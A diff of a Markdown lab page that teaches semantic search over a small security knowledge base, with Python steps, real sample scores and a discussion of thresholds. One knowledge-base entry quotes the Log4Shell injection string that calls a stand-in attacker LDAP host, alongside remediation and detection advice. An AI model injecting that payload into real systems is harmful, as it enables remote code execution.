@@ -1,6 +1,6 @@
 # Lab — Exercise 3: Semantic Search over a Security Knowledge Base
 
-> Follow each step in order. Write the code into your script file as you go. By the final step you will have a complete, runnable Python script.
+> **How to use this page:** Read the [lecture](lecture.md) first. Then follow each step in order and write the code into your script file as you go. By the final step you have a complete, runnable Python script.
 
 ---
 
@@ -21,6 +21,15 @@ from sentence_transformers import SentenceTransformer
 
 KNOWLEDGE_BASE = [
     {
+        "id": "log4shell",
+        "title": "CVE-2021-44228 Log4Shell",
+        "text": (
+            "Critical RCE in Apache Log4j2. Attack vector: inject ${jndi:ldap://attacker/x} "
+            "into any logged field. No authentication required. Remediation: upgrade to 2.17.1+. "
+            "Detection: outbound LDAP from app servers, jndi patterns in HTTP headers and User-Agent."
+        ),
+    },
+    {
         "id": "mimikatz",
         "title": "Mimikatz Credential Theft",
         "text": (
@@ -31,16 +40,7 @@ KNOWLEDGE_BASE = [
         ),
     },
     {
-        "id": "log4shell",
-        "title": "CVE-2021-44228 Log4Shell",
-        "text": (
-            "Critical RCE in Apache Log4j2. Attack vector: inject ${jndi:ldap://attacker/x} "
-            "into any logged field. No authentication required. Remediation: upgrade to 2.17.1+. "
-            "Detection: outbound LDAP from app servers, jndi patterns in HTTP headers and User-Agent."
-        ),
-    },
-    {
-        "id": "ransomware",
+        "id": "ransomware_response",
         "title": "Ransomware Incident Response Playbook",
         "text": (
             "Phase 1 (0-30 min): Confirm indicators, identify Patient Zero, assess blast radius. "
@@ -104,7 +104,8 @@ print(f"Embedding matrix shape: {kb_embeddings.shape}")
 ```
 
 Run your file. You should see:
-```
+
+```text
 Indexed 6 documents.
 Embedding matrix shape: (6, 384)
 ```
@@ -114,8 +115,6 @@ Embedding matrix shape: (6, 384)
 ## Step 4: Implement the search function
 
 `search` encodes the query, computes cosine similarity against all indexed documents, sorts by score descending, and returns the top k `(score, doc)` pairs.
-
-Add this to your file:
 
 ```python
 def search(query, top_k=3, min_score=0.0):
@@ -130,9 +129,7 @@ def search(query, top_k=3, min_score=0.0):
 
 ## Step 5: Run all 3 queries and print ranked results
 
-Each query should return the most relevant document at rank 1. Notice "how to prevent attackers from moving between systems?" matches both network_segmentation and lateral_movement — both are semantically relevant.
-
-Add this to your file:
+The loop asks each query and prints the three best documents with their scores.
 
 ```python
 print()
@@ -144,48 +141,93 @@ for query in QUERIES:
     print()
 ```
 
-Run your file. You should see (approximate scores):
-```
+Run your file. You should see:
+
+```text
 Query: how do I detect mimikatz credential dumping?
-  0.8923 | Mimikatz Credential Theft
-  0.6102 | Lateral Movement Detection
-  0.4234 | Network Segmentation for Defence
+  0.4056 | Mimikatz Credential Theft
+  0.3625 | Lateral Movement Detection
+  0.2496 | CVE-2021-44228 Log4Shell
 
 Query: what should I do when ransomware hits?
-  0.9234 | Ransomware Incident Response Playbook
-  0.5123 | Network Segmentation for Defence
-  0.4512 | Lateral Movement Detection
+  0.2254 | Ransomware Incident Response Playbook
+  0.2215 | Phishing Email Analysis
+  0.1662 | Mimikatz Credential Theft
 
 Query: how to prevent attackers from moving between systems?
-  0.8412 | Network Segmentation for Defence
-  0.7234 | Lateral Movement Detection
-  0.4123 | Ransomware Incident Response Playbook
+  0.3891 | Network Segmentation for Defence
+  0.2431 | Lateral Movement Detection
+  0.2054 | Mimikatz Credential Theft
 ```
+
+The right document is first for all three queries. The last query has two good answers, network segmentation and lateral movement, and they take the first two places.
+
+Now look at the ransomware query. The playbook wins with 0.2254 against 0.2215 for the phishing document, which is almost a tie. The reason is in the data: the text of the playbook never uses the word "ransomware". Only the title does, and the title is not encoded. If you encode `doc["title"] + ". " + doc["text"]` instead, the playbook scores 0.6208 for this query.
 
 ---
 
-## Step 6: Threshold filtering (Bonus Task 4)
+## Step 6: Threshold filtering (bonus)
 
-The `min_score` parameter already built into the `search` function from Step 4 filters out results that are not genuinely relevant, rather than always returning exactly k results.
-
-Add this to your file:
+A search without a threshold always returns k results, even for a question the knowledge base cannot answer. The `min_score` parameter already built into the `search` function from Step 4 drops results with a low score. The code tries three queries with two thresholds, 0.4 and 0.2. The last query has nothing to do with security.
 
 ```python
-threshold_query = "what is network segmentation?"
-filtered = search(threshold_query, top_k=6, min_score=0.4)
-print(f"Query: {threshold_query}")
-print(f"Documents above threshold 0.4: {len(filtered)}")
-for score, doc in filtered:
-    print(f"  {score:.4f} | {doc['title']}")
+THRESHOLD_QUERIES = [
+    "what is network segmentation?",
+    "what should I do when ransomware hits?",
+    "best pizza restaurants nearby",
+]
+for min_score in (0.4, 0.2):
+    for threshold_query in THRESHOLD_QUERIES:
+        filtered = search(threshold_query, top_k=6, min_score=min_score)
+        print(f"Query: {threshold_query}")
+        print(f"Documents above threshold {min_score}: {len(filtered)}")
+        for score, doc in filtered:
+            print(f"  {score:.4f} | {doc['title']}")
+    print()
 
-print("\n--- Exercise 3 complete. Open solution_semantic_search.py to compare. ---")
-print("--- Next: stage4_genai/03_llm_api/README.md ---")
+print("--- Exercise 3 complete. Open solution_semantic_search.py to compare. ---")
+print("--- Next: stage4_genai/03_llm_api/ ---")
 ```
 
-Run your file. You should see results only for the documents that are meaningfully related to network segmentation.
+Run your file. You should see:
+
+```text
+Query: what is network segmentation?
+Documents above threshold 0.4: 1
+  0.4338 | Network Segmentation for Defence
+Query: what should I do when ransomware hits?
+Documents above threshold 0.4: 0
+Query: best pizza restaurants nearby
+Documents above threshold 0.4: 0
+
+Query: what is network segmentation?
+Documents above threshold 0.2: 1
+  0.4338 | Network Segmentation for Defence
+Query: what should I do when ransomware hits?
+Documents above threshold 0.2: 2
+  0.2254 | Ransomware Incident Response Playbook
+  0.2215 | Phishing Email Analysis
+Query: best pizza restaurants nearby
+Documents above threshold 0.2: 0
+
+--- Exercise 3 complete. Open solution_semantic_search.py to compare. ---
+--- Next: stage4_genai/03_llm_api/ ---
+```
+
+At 0.4 the ransomware question gets no answer, exactly like the pizza question, although the right playbook is in the knowledge base. At 0.2 the playbook comes back, together with the phishing document, and the pizza question still returns nothing.
+
+So 0.4 is too strict for this model and these documents. There is no threshold that fits every search. Write down some questions that your documents can answer and some that they cannot, look at the scores of both groups, and pick a number between them.
 
 ---
 
 ## Your completed script
 
-At this point your file contains all the working code. Compare it against the matching solution file (`solution_semantic_search.py`) if anything looks different.
+At this point your file contains all the working code. If anything looks different, compare it with [solution_semantic_search.py](solution_semantic_search.py). The solution uses the same documents and queries and prints the same scores, with one extra test query and some lines of layout.
+
+The sample outputs in this lab come from a real run of the lab code. On another computer the last digit of a score can differ.
+
+Both points were also checked with more questions: 18 about topics in these documents and 8 about other things. The right document came first for 16 of the 18. "someone encrypted our file server, what now?" is one of the two that failed: it puts the ransomware playbook last. A threshold of 0.4 kept the right document for only 7 of the 18, and 0.2 kept it for 16. Neither threshold let any of the 8 off-topic questions through.
+
+**Next step**
+
+- Back to the [lesson index](../README.md)
